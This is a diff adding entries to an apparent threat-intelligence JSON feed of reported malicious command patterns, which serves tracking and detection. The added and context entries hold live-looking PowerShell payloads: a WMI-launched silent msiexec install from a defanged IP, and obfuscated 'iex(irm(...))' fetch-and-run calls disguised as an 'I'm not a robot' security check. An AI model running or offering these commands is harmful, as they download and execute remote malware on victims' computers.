@@ -905,6 +905,32 @@
     ]
   },
   {
+    "Pattern": "powershell \"$w=[wmiclass]'Win32_Process';$w.Create('msiexec /i <URL> /qn')\"",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-17T15:48:13.725000+00:00",
+    "LastSeen": "2026-12-17T15:48:13.725000+00:00",
+    "ReportIds": [
+      "cmxrqhcyc05670omlrvysypbi"
+    ],
+    "PayloadExamples": [
+      "powershell \"$w=[wmiclass]'Win32_Process';$w.Create('msiexec /i http://93[.]113[.]25[.]102/msi/e69378480adab23d /qn')\""
+    ]
+  },
+  {
+    "Pattern": "powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/f')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 811013",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-17T15:47:56.076000+00:00",
+    "LastSeen": "2026-12-17T15:47:56.076000+00:00",
+    "ReportIds": [
+      "cmxrqgzc8055u0omlez99bdld"
+    ],
+    "PayloadExamples": [
+      "powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/f')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 811013"
+    ]
+  },
+  {
     "Pattern": "powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/i')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 317932",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
